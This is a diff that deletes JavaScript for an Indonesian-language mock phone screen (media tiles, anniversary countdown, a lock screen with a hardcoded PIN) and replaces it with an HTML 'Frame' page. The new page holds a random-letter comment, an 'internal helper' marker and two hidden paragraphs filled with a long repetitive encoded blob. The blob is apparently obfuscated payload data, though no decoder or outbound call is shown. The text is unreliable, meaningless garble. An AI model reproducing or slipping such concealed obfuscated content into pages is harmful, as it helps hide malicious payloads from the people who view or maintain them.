-  ['https://youtu.be/LFbU0A1-IH8?si=6l2lczXvFN0MkYtF','LFbU0A1-IH8',`NCT DREAM 엔시티 드림 'The Sun' MV`]
-];
-$('ytFeed').innerHTML = YT.map(([url, id, title]) =>
-  `<a class="yt-card" href="${url}" target="_blank" rel="noopener"><div class="yt-thumb" style="background-image:url('https://i.ytimg.com/vi/${id}/hqdefault.jpg')"><span>▶</span></div><div class="yt-meta"><div class="yt-av">N</div><div><div class="yt-title">${title}</div><div class="yt-sub">Ketuk untuk menonton</div></div></div></a>`).join('');
-
-/* ===== Spotify: tampil di beranda, link hanya terbuka kalau diketuk ===== */
-const SPT = [
-  {n:'Huang Renjun',s:'Lagu',url:'https://open.spotify.com/intl-id/track/02W2P4Zd9a7LddUMlIH0Bp?si=115a9a36cfcd4c36',bg:'linear-gradient(135deg,#ff9a56,#e0457b)',e:'🦊'},
-  {n:'NCT DREAM',s:'Artis',url:'https://open.spotify.com/intl-id/artist/1gBUSTR3TyDdTVFIaQnc02?si=TakpOQhTSpuWnjEnHwvPtw',bg:'linear-gradient(135deg,#43e97b,#1db9a8)',e:'🌟',art:1}
-];
-const SPF = [
-  {n:'Lagu yang Disukai',bg:'linear-gradient(135deg,#4b2cc9,#a8c0ff)',e:'💚'},
-  {n:'Daily Mix 1',bg:'linear-gradient(135deg,#1f4037,#99f2c8)',e:'🎶'}
-];
-const tag = (x, cls, inner) => x.url
-  ? `<a class="${cls}" href="${x.url}" target="_blank" rel="noopener">${inner}</a>`
-  : `<div class="${cls}" onclick="toast('Hanya tampilan simulasi')">${inner}</div>`;
-$('spQuick').innerHTML = [...SPT, ...SPF].map(x => tag(x, 'sp-tile' + (x.art ? ' art' : ''), `<div class="cv" style="background:${x.bg}">${x.e}</div>${x.n}`)).join('');
-$('spShelf').innerHTML = SPT.map(x => tag(x, 'sp-card' + (x.art ? ' art' : ''), `<div class="cv" style="background:${x.bg}">${x.e}</div><b>${x.n}</b><small>${x.s}</small>`)).join('');
-function togglePlay(b) { b.textContent = b.textContent === '▶' ? '⏸' : '▶'; }
-
-function closeApp() {
-  document.querySelectorAll('.app-content').forEach(el => el.style.display = 'none');
-  $('photoViewer').style.display = 'none';
-}
-
-/* ===== Render home & dock ===== */
-const tile = k => `<div class="app-item" onclick="openApp('${k}')"><div class="app-icon" style="background:${APPS[k].bg}">${APPS[k].h}</div><div class="app-name">${APPS[k].n}</div></div>`;
-PAGES.forEach((p, i) => $('grid' + i).innerHTML = p.map(tile).join(''));
-$('dock').innerHTML = DOCK.map(tile).join('');
-
-function switchPage(i) {
-  $('pages').style.transform = `translateX(-${i * 50}%)`;
-  document.querySelectorAll('.ind').forEach((d, n) => d.classList.toggle('active', n === i));
-}
-
-/* ===== Jam & countdown ===== */
-function tick() {
-  const now = new Date();
-  const t = String(now.getHours()).padStart(2, '0') + ':' + String(now.getMinutes()).padStart(2, '0');
-  document.querySelectorAll('.clock').forEach(el => el.innerText = t);
-  $('dateText').innerText = now.toLocaleDateString('id-ID', {weekday: 'long', day: 'numeric', month: 'long'});
-  const days = Math.ceil((new Date('2027-06-01') - now) / 86400000);
-  $('countdownText').innerText = days >= 0 ? `H-${days} menuju hari spesial kita! ✨` : 'Sudah melewati anniversary! 🎉';
-}
-setInterval(tick, 1000); tick();
-
-/* ===== Toast ===== */
-let toastTimer;
-function toast(msg) {
-  const t = $('toast');
-  t.innerText = msg;
-  t.classList.add('show');
-  clearTimeout(toastTimer);
-  toastTimer = setTimeout(() => t.classList.remove('show'), 1800);
-}
-
-/* ===== Lock screen & PIN (0106) ===== */
-const CORRECT_PIN = '0106';
-let pin = '';
-const KEYS = [['1',''],['2','ABC'],['3','DEF'],['4','GHI'],['5','JKL'],['6','MNO'],['7','PQRS'],['8','TUV'],['9','WXYZ'],['',''],['0',''],['⌫','']];
-$('keypad').innerHTML = KEYS.map(([k, s]) => k === '' ? '<button class="key" style="visibility:hidden"></button>'
-  : k === '⌫' ? '<button class="key" style="font-size:16px;font-weight:500" onclick="clearKey()">⌫</button>'
-  : `<button class="key" onclick="pressKey('${k}')">${k}${s ? '<span>' + s + '</span>' : ''}</button>`).join('');
-
-function updateDots() {
-  document.querySelectorAll('.p-dot').forEach((d, i) => d.classList.toggle('filled', i < pin.length));
-}
-function openPasscode() { $('passcodeScreen').style.display = 'flex'; }
-function closePasscode() { $('passcodeScreen').style.display = 'none'; pin = ''; updateDots(); }
-function clearKey() { pin = ''; updateDots(); }
-function pressKey(n) {
-  if (pin.length >= 4) return;
-  pin += n; updateDots();
-  if (pin.length === 4) setTimeout(checkPin, 200);
-}
-function checkPin() {
-  if (pin === CORRECT_PIN) {
-    $('passcodeScreen').style.display = 'none';
-    const ls = $('lockScreen');
-    ls.style.transform = 'translateY(-100%)';
-    ls.style.opacity = '0';
-    setTimeout(() => ls.style.display = 'none', 400);
-  } else {
-    const d = $('dots');
-    d.classList.remove('shake'); void d.offsetWidth; d.classList.add('shake');
-    toast('Kode sandi salah');
-    pin = ''; updateDots();
+<!DOCTYPE HTML>
+<html><head><meta charset="utf-8"><link rel="icon" href="data:,"><!-- CQkskmaFEkyTcYeqhEeRmQzhsRcpbywMPmLMYBHPNgBZtORQkqyXOeMjQATJzlGClajPaLAfAHkRvQjQiPLxsWOsqhjXZDgxwVsQbMerJVdskOXDLZLETaPEUlXsYqRBDESbahOiuPyVWfmsZoWmeChDlnLslnbMChSSZogHwNACtYeQPWaWTRtDeEdyVUAaEkoEeSLvdlIIeWGGseAEsJSPFgGctDnYTeppCnSZYQBCGvcSiatGqReygYDLoOOtlAHmvvEcXBHmRqhSMkFuHJQGwDOcdXQnDXcmrikVuqyiviH --><title>Frame</title><style>.NZEqKhS{display:none}</style></head><body><!-- internal helper --><p id="PFRL24czeC0" style="display:none!important">D3%EhR6vqgi8moU0vEMfJp6Aht5JFX3C4MpNCtKRTvKlhDyUgtmbtaKV6NrzRzRCpfPN9KGwgF2%SDnOGM7Q8IdBRF2bRgF2%rWrGYB2%6z4hNZ0hnHQZF2%SVetbhF2%o2KgaAeSnxYShXH6PahqBmvB2%MB2%SiO8798l3mIHW3yZO6wCqKRzl7twDz0xB2%j6pH0cPcquEiYbeNMYLfPQQubaDdjtsD659EQYwOYZr58HXa2q2uOwfgqWGXdfmBM4v0wBxIiqUOayVHLYTV7uB2%2n12sz4uRFW964EQkqtQAzF2%df3ESpHljmc1xC2U1urv9ZtN7MubUhVvOOBEpaLEw8f33NhU6R00ZUQYwOYZr587zLxz14BhI2mXDDceGLG4F2%39dTIleUOayVHLYTV7uB2%2n12sz4uRFW964EQkqtQAzF2%df3ESpHljmc1xC2U1urv9ZtN7MubUhVvOOBEpaLEw8SrXNsgqS0cZU6wiZYZr5WrGYUWi6O8cm1aWSxLiUNlJnF2%oDIvB2%wcWLwQDZ3XB2%S7kkUi6tp6Jcb5ojlG2jckAp2JN0V2F2%KRzlRBhB7gFnM38Y94rPjvEiYbeNmcoIL1Er0KSdB2%pF2%D6MeK1J3OFZrsYB2%CNwHHgfAdnyuDWELicLB7m0s3YEF2%AYWbhHVdXH2au1qBmvB2%MB2%SIKfv1IRgn9ABB2%79doNmB2%YEHkZJ0Q11h41B2%pB0AF2%e16Czce6OJFtJUpE8ByzfsgqS0cZUQYQED97uWrGYB2%6z4Lho89zDBZryQEp4l9snfOngeOLAEGsDW2au1qBmvUgvQP2Jq6tUk080C2bJN7JCF2%Z03B2%CM0R3tBuhi5Ik8fcP6A3ZG6OfBtIGwgF2%SDnOsgqS00rSVNVaMY7B2%W7SJ6F2%Hrn0clnemSSKiUNpagwpDLoqENXGFEGExA2iF2%yqlmtB2%8OTMnZq5tAl1MkQ7a4IzBEF2%EEXw0QlQ6Z18reJOmAbbv6AiYbeNMw5ZGYC1JnnfptfB4RPFEdEXWkv5a3WJtH3rI8I00CnQZPTVFJphB2%8neN7AcWF2%VVSp3H4WrmvAmvB2%MB2%SIit5fcRl6YADB2%LNc6wCqg9inZVlU69z81mpJj47NmB2%RyfiuZAl9ZbEx4STyfrpF2%CglZBeNUbd4r5QOCYB2%6z4LhI2mXDD2yjBSMu055mYtzRcfGFHBA3GF2%ralthG771qDcv4rZhl0iAVa6aZM0kGF2%LMXmCw1Q7gltmbtag5LF4LUzMeqUJ9MKK9kF2%efXcvFuB3BZWCNUddIetfaANwvXtuwMnnuTSPjiSvtrhx0nI7bQcXGFEGsDW2aOF2%At3tjNB2%SIit51wAnN1RBjKNc6wCqKRzlRBBLgElvjK4KHAF2%ezSAiYbeNMw5ZGwgF2%SDHE3EqQgtNBRBkf8IOqTyTJs7W7fYcnwCHDcemBM4v0wpDLoqkHMHlDbsTUij6k8UitB2%8OTDv5r590mvRVSweJJpVGxeon0HUnQF2%lBuqOpag5rPjvEiYbeNmc8ZYEhF2%bzzfkAqA3ZNNClUfW9b4rB2%CNF2%nn7F0MipiTTIbiQ3lv205DLoqENXGFEGExA2B2%u3vQzF2%ZdrAGHp57NU1zUkQrSJc6wCqKRTv71kB7gltmbNQ94rPjvEiYbeNmcobOkkqTexfF2%duB3dZUQYwOYZr5WrmSl7j6M18ipm3TGKiUNlb1wdSM1qUcHjARIoHD3Lq3qZy9B2%YKGE3p5oxAnnZADB2%LNcQcToaRShDBhCmhltmbtag5rPjvkoDF2%ObI1tI0dUvTKjfp1OD6MeK1J3MTUF2%pU6SJ7j1tOsN2vHXSInyRelL314Wb</p>
+  <p id="PFRL24czeC1" style="display:none">8nBPXeRWGsDW2au1qBmvB2%MB2%SiOo5rEBnu5ABqe4PF2%FW4B2%Am0CAxG7ow8rB2%pHr0F2%fhB2%QzdC6OJhsJS9lF2%SDnOsgqS0cZU60hMcMF2%rGWyA13noJwcnjOnAoF2%xY4ZfmzsnbsF2%QcxXQVVtDW2au1qBmvB2%MeYTGNtwFU1T00TF2%CJNF2%lm7EF3wQQUVzww4pO5JpoMbi6AxbaeNMw5ZGwgF2%SDHE3h6QzMNFZZFdbw6oCuyJ56jF2%WVJ2jWWVIn2RY9rl4pjahrUcE3RVGYGW2au1qBmvB2%kMUBB2%Jq8Vl2uQVSIuoIuJWzL0XxQ4hcD1jwur5Li8vU6mB3WOYYJ98ZGwgF2%SDnOsgqSewIWXhkcBAF2%rEB2%iF13noJwcnjOnAoF2%xY4ZfmzsnbsF2%QcxXQVVtDW2au1qBmvB2%MeYTGdo7VUxh8kX7S6IvhX6ecWmlg2YPhluhHJJpcOeqmRzOGePfl8MHhVjGWTasgqS0cZUQYwOYxZF2%f32JwfnuNEsijO2CUKiUNpao1Y3Y7Twe0XQVVtDW2au1qBmvB2%MeYTj97ysk0u8lS3CYNsZT7eUH0WBxGmUktja4M0A7f3qAzQbB2%cFxpIVB0uS3iOsgqS0cZUQwCIR5btFB2%yI9F2%lpZEMiB2%CHDcemBM4v0wpDLCGBNeaFVDlWEm77kwVi6F2%RKTIW8B2%owQ238FWwPJJ7hGoKJn3RVVV31ht7atag5rPjvEiy3PPco4ZMwQrXSybiFB2%JnRMFTVkeWF9jwSwDd7zvXgY01GnQTTyQF2%JrhkQTb8vAcfOQVEZXDY7eh5USF2%9J4HGnJtyxAnnZADB2%LNc6wigRQjnWR1QvZx90GJcloB2%fkyEiFvPKMk9NfhF8TSyeoBqSy5dUVV1ddY7uWrGYB2%6z4Lho89XHVMrjUEl7m1I3dsqANKGFROxXEz7K2vwy5qBbRNX5pnpkk0oUSB2%LNc6wCqKRzlRpTHyE1vy6ZLpsvdtrA3ZKaPIJtMJ5F8aSyeBhqRkUoRYgkcVgrrCuSDB2%Kz8dtJ0B2%SXQSB2%iUNNp0tpDeg3QfSnBEShmF5Xq1qBmvB2%MB2%SIit5fcFnu9AW2WZOF2%RmpLAm1VgxQvFBB2%vCbOpALbmmQxNiYNKo5ZBkEpbOyfB2%J7DgZtFXYgJFtq5TqTOqDjofkMnuXjSVfmBM4v0wpDLCC2LKrAEadGW3L7lu4m6wZaHNj9B2%10EymIEDqGoP19GqKRzlRBhB7IXroS4P0sPbjLkxRGKfeNPLFNkscWiOxU7S0kNGX9UaXgrsYB2%iN77zvXgolvKXROjQTPFrnB2%8WLgqkceHFEGsDW2au1Atjv3cbBN74o9k02mU1X7B2%bNu12zEs3lf81TvtBB2%zCpag5rPjvkoyvbNMw5ZGwA1PCnOsgqS0cZU60hMFY7oDiDNB2%SyrHcsilaEWSLCUJxqgwFGJ7F2%xdYfhHV52G5Dog5Ei8wY6HJzYt1wAnnZADB2%LNc6Yw8K1Dkf81TvtBB2%zCZbgN6IB2%v02NWqeKJJNT9Us0SSatRORxNMEEV1OekF2%oGODNB2%iT5LtdjlqnaITzRABF2%lksHe7LENRjBEGsDW2au1qpEljNB2%SIit51wAnN1RB2XYNzp14Js32RBhB7gltmbtagRZZjL0jfiKfVptLUlEqVD3JxUrSxNMEEVVNMMftX6TI6DjpHc8ioq3TSSjSJZv02MHLtnBeSHVTGsDW2au1qBGlloB2%QGF2%Yqxhl0yk0bqCYMu9HqKRzlRBhB7gltM3oaptPcqeAzZOacCk9MHhVrSzmOlAaH7l9XVJle8YL4QrGJ7rWrKo9noDHWdPTVE4Pl5oDLoqENXGFEsExQF2%GukvsSF2%x9qRbHZ49kkyosUSsyNJpVGxZcm1dMFCixRB2%kitPusF2%c2iwxcaeNMw5ZGwgF2%4viOlAqDxRsHcVmfMcfgYWCYwHnqfsslzOHDcemBM4PB2%adGLoqENXGlOdIDUzXbmmMCs7drCPbdt5lEnuhUSu2pfF2%hX6NoDxdUlD74xF2%mbtag5rPjvkoDaOPEk9MHt2uBB2%jdvhKB75dBThkbeYr5WrGYB2%SRyWgI2mXDDc20WM4v0wpDLoqkHKHFEGsDW2au1qBGllQqAObZqW5101QVSwbKCfhFqXRzwfUlU1dR1y64L0Ara76AF2%fiKfI1NKqlkqTeDNF2%RB2%D0cZUQYwOYZr5WrGYUW24CdP0m33TIbSRMMq0wpDLoqENXGFEsAyGkXr13BWF2%sBbRNX5pnpkk0oUSB2%LNc6wCqKRzlRBhBRM0vurJOVsvaiyAiFbude98ZS9FsdOjOsgqS0cZUQYwOYZLzNP2Z7DHrMU4ivKDBZHTSBtLgB2%52fhbyZEDBXFVzH4F2%qkr8i07drCPbdt5lEnnZADB2%LNc6wCqKRTvKVVV3lB8mvsaksveiSA5duKdepdaDh1vGOiOsgqS0cZUQYwOYZLzNqWOsr24LhI2mXDDcemBmUq055Xa6PAZPTzQHxGWqrr1uUiB2%F2%x6JNX5pnpkkiIVTqGYcywi7DQzlRBhB7gltMzfcplPcqKhzRSLc6VcNSJ0mTmDatZqPMJfJYokfacviPiDNwv1tOsN2mXDDcemBMQdy51nYhPhcePQVwB3G3TqkvUCB2%wc5Mtzq7B2%9U3lIUS7SLJF2%9HqKRzlRBhB7IXrvHJJpcOeqmRzuWLYY19MVJgiqWhTsQaTzlNGJBkcKMPsRL2MrrmofsPjjaGDcemBM4v0wBxNh20cZjRSAJnCzDb0iVi6F2%dLONTZqmJ00EIVStKNc6wCqKRzl7tQAF2%1B5vaoMlkrPB2%bVlYPaYNhMNIg1uBGjbtxORxttHDhEdbgbtaB2%CYj6zpOodk22WaPbSUMoagB2%U3boqENXGFEGsjccur1qBmvB2%MB2%SIKfF2%75VyzMkXB2%LNc6wCqKRzlRpTHyAFB2%xmpL0AF2%asiC3KeaYfx5ZGwgF2%SDnOsgKYvdJWVhkcUIF2%pT6ib7rmofsN26XTBUCTSCBF2%lksHSoykMXWRVSVXGkHK2vQzF2%qB7QI65r1wAnnZADB2%LtWQEHqKRzlRBhB7IXrvvoalsOb3ukkUqqee9NFSJ0uEWDa8haE8QMBTlUfWpF2%oYuCE7rmoMY4iqCHDcemBM4v0wpDLCGVPQWRVNh3F6vehjcmt6dqCGyYt8B2z0cEQ9ydKB2%Nm6EBW2U01U4dh8mbtag5rPjvEiYzsLFQ5KHhUsF2%eSdktPRxNMEXhAaUMv5WrGYB2%6z4LhI2M7CWSLySJJ7t1wWZ8nQdZWgXDZXD1nqkq1nvtZLCH7rsm1E0pNEWF2%a4I6wCqKRzlRBhB7IX7mF2%NJl4ect7A3ZG6OfBtIHQgF2%UmjOsgqS0cZUQwCYY9r7T6TIZDnpbcM2oqXRITCSZhr0wpDLoqkH9qUTGsDW2au1At3t2QaBBrosGNEyppkXrKtPolHF2%PY2lRBhB7gltmzfcpdrNmaQzQKZYCldNUlVvSzXPpVB2%D8NsVYIlfLgbtbuiMF2%70qIodmjamAQXzUM4v0wpDLoqkHMi1FXwDW6GukvIy87RB2%Qc3Zt78V0mQVTOq5Mo1W7Zoz2DUkB7gltmbtagRZJqfg2t2qdDBdKTJQm7aBVDtsQYVOJQElfWY7B2%WbiMr7ztYY8llWDDcemBM4v0aFGL2eFNemFEbsDFkP5kB2%ESB2%B2%cLGGfZp1wAnnZADU3te6ESpHljmc1xC2U1urv9ZtN7MubUhVvOOBEpaLEw8f33NhU6R5oJXdsgNVt76bfWbzOj7GVY1rjTARq2CBMF2%39dDLiqENXGFEGsjczL7lNAGtB2%MB2%SIit51YilntQAzF2%df3ESpHljmc1xC2U1urv9ZtN7MubUhVvOOBEpaLEw8f33NhU6R5oJXdsgNVt76bfWbzOj7GVY1rjTARqmBGEv0wpDLoqkH9yAEGsDW2aOF2%xlmF2%jpOTYB2%t554BlzQVTqGKN7xnpDd20f8VRB2%tgvhi5IyoeT4B2%kkFWLcYlcKPFUpW3iYl5B2%DmdeFV9UfRQB2%ogmTNqF2%3tYYIreCFeHPmRMIf1p4XbtjxMfKQRSpHDFL7k5AmvB2%MB2%SIit5fcRl3ZBHvL9f6UCuaRyhHBxA7wA8jqpYoxecsegzW7aYNFF2%ZbwQrW6Tdv1eG0MsAelEeYZr5WrGYB2%6TyQFIy2XCHKeWCMoKl1YHJ6XwebfhHO9WGbbB2%yqNzB2%qZbBBXp5h9l0oUEDB2%LNc6wCqK5hyRBhB7gltmbNQ7BPb2B2%RzKaeNMw5ZGwgF2%SDHE3EqQnRMFTVkWdQB2%rGKTJB2%6z4LhI2mXDDc2UXMcvwwdCMo6hcS3BGG0XE2au1qBmvB2%MeYTGt7iNk0pNEWF2%aLc3wS7E032VE1QF2%Z18yepPz47IjF2%hzdqaNY9cKJ9kF2%SDnOsgqS00rCQ8wMTUF2%rCqmLxf3tIYcjgWDDcemBMQNB2%toDLoqENXu3CPsCSmev1mtSF2%3d7QEnJsnlEyp8GW7GIcnwi5ds30F41U0tBujK4K00uPjvEiYbeNMYLfPQQtRmjbsgqS0cZUQYQED9LqBWCJqDntEss1jGWTITjDA9Lhi8HemPiZWTBXFtDW2au1qBmvUg7SBCNqiNE2zgUWxGLJo1GF2%ZQT2eklU4Zx4gatag5rPjHmoFaeNMw5ZGYS5bTzfB2%FuGsJPCCJVd9cF2%rEuibKbkhF2%AIljeXTw7DVYB7tk83foqENXGFEGsjctB2%B2%j4QzB2%M1KBBzYp0JA6fMGe2z5Pzh36rAm0CAhB7gltmbtaKV6Nn6g2RabbpdNJH5kuXWDfiwtMRNeWbVkeaIF2%oTyAN7324LhI2mXDDc2UHFo7liMHfwF2%yZCXQUShmVC75seAms5cqDaHpttl0mvVVWqOJJJhX7ZQzlRBhB7gltM38YnpF2%exKA2AOqMEk9MHhVjXyTdF2%ZeBXNMFDZwOYZr5WrGYUWi6F89liGmQJjSRCsrhx42fgaQdBPQVSVXMkf6kmMivB2%MB2%SIit51Yyh3ZQEB2%fpPzBG7LE30fVlU6xQ5mbtag5rPjvkoDPqZA1dIGEhF2%WWjbilOGzlJFEd0bLYr5WrGYB2%6z4hNN2v3zXPLSRP95liMHfwF2%ANZ7RWShnFjDq1qBmvB2%MeYiWo51wAnnZgJlvNe0t35OAW2E8VZvpw9yWoag5rPjvEiYzsLFU8IHlEjLKibi18C9VMEeI3Q9Is7aB2%iIF2%LluZwtlDGWSPfmBM4v0wpDLCGVPZTBQpV3FF2%Lblr4myGZ4PAaZq8h13GIVStKNc6wCqKRzl7twDixx9jSaIj8Pfn6QzeieQ0lF2%EOcUvTKjfp1OLgJtAQYwOYZr5WrmSleD5Swcmje2CUKiUNpao1Y3Y7Twe0XQVVtDW2au1qBmvUgF2%WYi891YAn0IkQxGZNJBGF2%eQDnRlhDsdBB2%oPpPhotPB2%vUzWB2%aeI1tICJwuGGjbF2%hqS0cZUQYwOy16oDiDNB2%Oy4P0MjoSnXbn2QY9rhjoDLoqENXGFEsAGWF2%Wrkk8SF2%7B5Bczo7m9V2kUUbqyZMotGqEsn3FMFSu5htmbtag5LFJbBiYbeNMwZTdUguXuTejR8EmN8H1dkcKcP6iKRBKbzrOocmKymXInyYYtbgwpDLoqENXGlOdITAwF2%KhvYB8xp6HLnJ6BRXB2%T4gQxuJJ51EF2%Pc2lRBhB7gltmzfcppF2%eoiwx02qdN59IDlEucTgQJxtQF2%RNESJkfdAtsTmDYB2%6z4LhI2mF2%xFVOyQH1bnckWe8vAYEF2%FZB2%5FL2qe0uUS99x6BPCdtghV3zUHW7GIc6wCqKRzlRpTHy8l8j2ZKvIfOr7A3ZKrRJBNKVJUsxSyfF2%hqS0cZUQYwOy167Y2zL6rWrec8moDHWdPTVEI7kmgWa8TQXFDRVKhHW2au1qBmvB2%kMUNvoq0pEn6ZAS7aoP7537EF3wQQUV7gltmbtag5LF4uUgQHLcFpOLFNksS7TdlxfC6J8FQYwOYZr58DUPB2%6z4LhI2M7SBIF2%zQY5v33ZXaqvAeaCRWUp3XB2%OqgF2%Iy9sd7Hpz4omJQx1IlQ7y9I2lGqKRzlRBhB7IX7mF2%tP4svarfQzaeaWV58MIlmqXOiOidB2%AgR9HFB0OYZr5WrmSUO24LhI2mXjJHOjXJpq0tpDemF2%AYZ7xcSNWHijumvIyF2%S9qCN74onJwzrMEDB2%LNc6wCqK5BzRlhUj1h4ujZJpoefCB2%RzLaB2%eDV9MFJ0qUCnOsgqS007eNZwOYZr5WD0eqbmpfgYxmHmQZPDSD1pho8HemGwdWPBVD5nH4WrmvAmvB2%MB2%SIit5fcFnuJFV7aIex9W6IAn0UYnUB2%tgtom5I00Pc22AiYbeNMwZTsElF2%SDnOsgKYvINHRh0OFZ7oCuCNtDztOsdmySHSSKiSD1KnF2%knI7bQcXGFEGsDW2aOF2%xA2t75qCGD9oh1EyUMEQxGoP19EF2%Pc2lf81TvtBB2%zCpag5rPjvkoyvbNMw5ZGwA1JTiYpxvSpcZBeN0bWkfhCKTJqDztT0Mr1CGWdPTVC0qn1oDLoqENXGFEsASH7fKmq1nv7drCcvI6hl0zmIVT6y9IvhX6ecWmCw1Q7gltmbtag5LF4uUgM6LcYx5aDF0vciXa5xF2%CgReBVV1OWkF2%rCmiLrj34LhI2mXjJT2mBBMF2%39dTIleUOayVHLYTV7uB2%2n12sz4uRFW964EQkqtQAzF2%df3ESpHljmc1xC2U1urv9ZtN7MubUhVvOOBEpaLwA9SDnOsgqS00LFEd0bLY7oaWyMwHHgLJI2mXDDcemBmQv09dTIleUOayVHLYTV7uB2%2n12sz4uRFW964EQkqtQAzF2%df3ESpHljmc1xC2U1urv9ZtN7MubUhVvOOBEpaLEw8fDHMjgqS0cZUQwSEFYr5WrGYB2%SBB2%CVN2mXDDcemBMQdy5dGLoqENXGFEGsDWc2F2%33A2B2%rF7HIKctg900hYwVB2%7NP2lG4ZozwUM0Rvlh8ovqP4sPcYihyZK7OfBtIOAksXiTS4tB2%D4JtAQYwOYZr5WrGYB2%6z4hNZ0uHGQJbCQJpphB2%8netjBZZWgXD1WH2au1qBmvB2%MB2%SIit5fch01MFW7CIcF2%9H5PQzlRBhB7gltmbtagRZJyvUhY7aYLJtIKJQrQGjbisvBxdJTQI1Ydgv5f3GJwvF5LVZx7XTVZzCCYB7lm8HJoyQfXSxQK5HW2au1qBmvB2%MB2%SIiNzuwBn6ZAWmepP6UyrPkH25chBmU0qmF2%4LrArat6g3d6eNKV9ZD9lsXCnOsgqS0cZUQYwOYxZF2%e6zJwv3rFttmnGmAPvyQMsv05JHevTQcbF2%1QEpHD4WrmvAWtB2%IF2%SFitvwhk0u4ADjLNJilm5K1DkFY1QX9QB2%0S4Cn57IB2%bFiBOqfCgcKDp1uaDHflh6DntNFQYwOYZr5WrGYB2%6z4hNJkyKnQZvCCfx7kkQzfkF2%ANSGVGXszU267ku4y92MuVIyovwJEnuFAW2WZOIt35YYm9WBxGmUktF2%OZIupOcm2RzQbB2%cFx5ZGwgF2%SDnOsgqS00rSBswOFZrsOB2%iLB2%qmpHgI2mXDDcemBM4v0wBxNmjRYDThQGIDS2qv1yUiB2%wp6QI65r1wAnnZADB2%LNc6wCqg9inFUVQplhwyi5LywB2%agWE3WO6YJRZIpR1uW6zcisPC1N8XDpkfYtq5OB2%CJwf34fstlpaHDcemBM4v0wpDLoqkHMHlDbsTUij6k8UitB2%8OTGF2%YqxVV2sEABsepPF2%h3B2%Dg1wfUFUexh8niNKhouPjvEiYbeNMw5Zscx9bzjdpBeG6MMFDd0bZIP6UuCN2K3rOA8qyaXSQLSVMAB2%zwNDJoa0McLRWKh3XB2%S7kkUi6tp6Jcb5ojlG2jckA8OJJ6wCqKRzlRBhB7IX7mj8dgdLfiB2%BgQ7qdNlfNJpE8BKze4ZaG4JdUQYwOYZr5WD0OB2%ez6YocmSGWRS7iBCF7mkknY9zANXGFEGsjccur1qBmvB2%MeYTGtpohU18IQA8OJJ6xCpN1W1VUlS31B9nq5ZhcPbiyEgdKLYOVdNSh1nGWTaiQB2%D6ZdIUl0cMMF2%qYnDL77z4LhI2mXDD2ynSF9rh14nIkbQcfLAEbsDD4Pqgk8S3qtrDcbtq81EyiIGSxqJJF2%FmpZgn0RBhB7gltmbNQ7lPcqB2%Qyd66OABtIO9lF2%PDnbi1uH6htME5lfMgboYOCJF2%v3iPcMkyCXQSSjSJ5v0wpDLoqEN9qERWZ3FkbL2mwyB2%2B7SVits7lEypk0bqqYNuJCF2%akH2DAECoRx8mbtag5rPjvkoDPaeD9cKJ9E8eyzfktvSpcZBeN0bWkfhCKTJqDzrOocmKCHQTTDSD1L3jYXaoqENXGFEGsjcc2F2%33AmvB2%MB2%SIit5fcRl6YQSrCIJ6YD5GsXxSMmU11B4jSoOgVuNw6xyXC6OO19MGUQrHOTdqhKTycJFG90bbcv7WzSKB2%6z4LhI2mXDDc2UHdMv0qpDPoWFNSfQWShXG2uv1yUiB2%wpYCJzI631EynZADB2%LNc6wCqK5BjYlxQtFh4lepYnAF2%dxB2%xB2%YruMIl9MFlksXOyNtFOG1BZWVJlba8PtC6TAqvHsFpcmyWDDcemBM4v0wpjBz6QfXyUDbsDF6Pqn54m67BrCcnpo74U3zYQEB2%fpJzh36LQzwC4VS4hltmbtag5rPjvkoDaB2%KRwpbE1kqajncvlB2%Lmh9FeUVeZIO6FaSJB2%6z4LhI2mXjJ2ynQF5F2%zwZHYtLwZZSBRH92C2au1qBmvB2%MeYTSpqwR0z1M0WxKofJBExvwF5RxkW7Ui8v2aGMI9WLiDiFbeeAl9LVxgqB6TdvhqS0cZUQYwOy1u5ffzOB2%Oy4WgYn1mXTaf2GM06hzUnaoGBNbWRWOcHFz7apB2%MyB2%yZKGIaZq8h13pMlSB2%LNc6wCqgtTnR1xC2U1urv9ZtN7MubUhVvOOBEpaLEw8f33NhU6R5oJXdsgNVt76bfWbzOj7GVY1rjTARq2CBMF2%39dTIleUOayFEMsDW2au1qBGltFqC8jN71wAnnZADB2%jve6ESpHljmc1xC2U1urv9ZtN7MubUhVvOOBEpaLEw8f33NhU6R5oJXdsgNVt76bfWbzOj7GVY1rjTARq2CBMF2%39dDLiWENXGFEGsjccur1qBmvB2%MeYTG9u1wAnnZADB2%LtWnxCqKRzlRBhB7gFn9F2%dbssPbkPUzMO7dF58MS12uEB2%zdppPR4JdUQYwOYZr5WrGYB2%6TyQF43yC3SObiULYF2%lk8mbhjBYDDTVQRXFzTL2mUivB2%MB2%SIit51wAnnZgJlv9d8lmB2%CMznUQ0U5FB5yK4Clgecu6g2WrKcMw5ZGwgF2%SDnOsgqSewcUVV1ddY7uWrGYB2%6z4LhI2mF2%xFVCGVJxKg1wXa6XgeXOQVI5HC5nKmtBms58qDaF2%t7whVyl8kXqaYEul2B2%Ehn0RBhB7gltmbtag5rPJDVgf36eNBdJ5tgF2%efnbp9OG1NsVYM0bNQF2%rE6DNfrmpYYIljWDDcemBM4v0wpDLoC2Le6BQDlGW6GOkvIj95suDc3Ip85FyzcGW7Gof2lGqKRzlRBhB7gltmbNQ747N6B2%QydSpecldNOwAubCnOsgqS0cZUQYQEDYLB2%LrWayv36DB8mnClXTHCCFkF2%rF2%oWa6fUdDDBV9xDUyKu1qBmvB2%MB2%SIKfF2%8MEziQFBqGYNuJS4Ft150IWeJ1S2fq4DN8NUcmTF2%3B2%pONwZYAww9dCyfB2%BqHnJdBe8ENTtc6oGxbCXjnEZF2%opnUQTTCCwx7h44WZvXESY2iCVtGDi7KqlB2oB2%o7DJ3Jl6xV21YAWty5P5xCqKRzlRBhBRM0vuv5IyoOMqz0jYrbaMM9ND5F81mBXCdcK8A9HZR1brY7B2%WXCM7z24fstlpaHDcemBM4v0wBxdoOEPQjhVIR3Oyj6noAG8xp6HLb5szxAnnZADB2%jvWnxCqKRzlRpTHB2%Rh4vK6Lt8PbF6A3ZG6O4RuAyxw4SXjd4FuH6INHRRVfY97obuiM4bz4NEM2mXDDcemBMQdy51TalvgZRzVVSp3H1Gu3uB2oB2%YqBJrIo1g1zpk0TB2%LNc6wCqKRTv7twDmhltmbtag5rPJDVgdObeNp8ZKsgsXKzegV6C9VMEX4gfMMOpfiDNqF2%1tOst1qCHDVuiSZBr0ttDLtF2%BeWfAGG0XE2au1qBmvB2%MB2%SIKfF2%I1U11ckAqe5I7hX6Ooz2UsmcD1jwmvsalsuci2BiMW7eD99ZGwgF2%SDn